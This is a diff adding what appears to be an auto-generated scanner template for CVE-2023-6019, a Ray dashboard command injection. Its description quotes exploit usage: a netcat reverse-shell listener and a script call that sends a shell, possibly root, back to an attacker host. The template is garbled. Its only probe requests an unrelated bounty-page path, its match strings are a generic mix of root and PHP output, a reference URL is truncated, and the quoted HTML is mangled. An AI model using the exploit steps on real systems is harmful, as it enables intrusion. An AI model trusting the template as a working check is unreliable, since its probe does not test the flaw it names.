@@ -1,0 +1,136 @@
+Id:
+VulnIde: 'vuln-Tss-6104'
+Name: 'cpu_profile 参数中的 Ray 命令注入 (CVE-2023-6019)'
+CVEId: 'CVE-2023-6019'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/bounties/d0290f3c-b302-4161-89f2-c13bb28b4cfe'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】cpu_profile 参数中的 Ray 命令注入 (CVE-2023-6019)
+  
+  【复现要点（语料节选）】
+  %3Cp%3ERay OS命令注入RCE（未经授权）%3C/p%3E
+  %3Cp%3E用途：%3C/p%3E
+  %3Col%3E
+  %3Cli%3E
+  %3Cp%3Enc-lvNP 4444%3C/p%3E
+  %3C/li%3E
+  %3Cli%3E
+  %3Cp%3Epython 3 cve-2023-6019.py com-t 192.168.1.13 com-p 80 -L 192.168.1.14 com-p 80%3C/p%3E
+  %3C/li%3E
+  %3C/ol%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  Ray OS Command Injection RCE(Unauthorized)
+  Usage:
+  1. nc -lvnp 4444
+  2. python3 cve-2023-6019.py -t 192.168.1.13 -p 80 -L 192.168.1.14 -P 80
+  # ========================================================================================
+  # Exploit Title: Ray OS Command Injection RCE(Unauthorized)
+  # Description:
+  #  The Ray Project dashboard contains a CPU profiling page, and the format parameter is
+  #  not validated before being inserted into a system command executed in a shell, allowing
+  #  for arbitrary command execution. If the system is configured to allow passwordless sudo
+  #  (a setup some Ray configurations require) this will result in a root shell being returned
+  #  to the user. If not configured, a user level shell will be returned
+  # Version: <= 2.6.3
+  # Date: 2024-4-10
+  # Tested on: Ubuntu 20.04.6 LTS
+  # Vendor Homepage: https://www.ray.io/
+  # Software Link: https://github.com/ray-project/ray
+  # CVE: CVE-2023-6019
+  # Refer: https://hunt
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-11357）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=111357
+  https://github.com/FireWolfWang/CVE-2023-6019
+  https://github.com/ray-project/ray
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: cpu_profile 参数中的 Ray 命令注入 (CVE-2023-6019)
+    Description: |
+      【语料描述】cpu_profile 参数中的 Ray 命令注入 (CVE-2023-6019)
+      
+      【复现要点（语料节选）】
+      %3Cp%3ERay OS命令注入RCE（未经授权）%3C/p%3E
+      %3Cp%3E用途：%3C/p%3E
+      %3Col%3E
+      %3Cli%3E
+      %3Cp%3Enc-lvNP 4444%3C/p%3E
+      %3C/li%3E
+      %3Cli%3E
+      %3Cp%3Epython 3 cve-2023-6019.py com-t 192.168.1.13 com-p 80 -L 192.168.1.14 com-p 80%3C/p%3E
+      %3C/li%3E
+      %3C/ol%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      Ray OS Command Injection RCE(Unauthorized)
+      Usage:
+      1. nc -lvnp 4444
+      2. python3 cve-2023-6019.py -t 192.168.1.13 -p 80 -L 192.168.1.14 -P 80
+      # ========================================================================================
+      # Exploit Title: Ray OS Command Injection RCE(Unauthorized)
+      # Description:
+      #  The Ray Project dashboard contains a CPU profiling page, and the format parameter is
+      #  not validated before being inserted into a system command executed in a shell, allowing
+      #  for arbitrary command execution. If the system is configured to allow passwordless sudo
+      #  (a setup some Ray configurations require) this will result in a root shell being returned
+      #  to the user. If not configured, a user level shell will be returned
+      # Version: <= 2.6.3
+      # Date: 2024-4-10
+      # Tested on: Ubuntu 20.04.6 LTS
+      # Vendor Homepage: https://www.ray.io/
+      # Software Link: https://github.com/ray-project/ray
+      # CVE: CVE-2023-6019
+      # Refer: https://hunt
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-11357）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-11357)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-11357). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
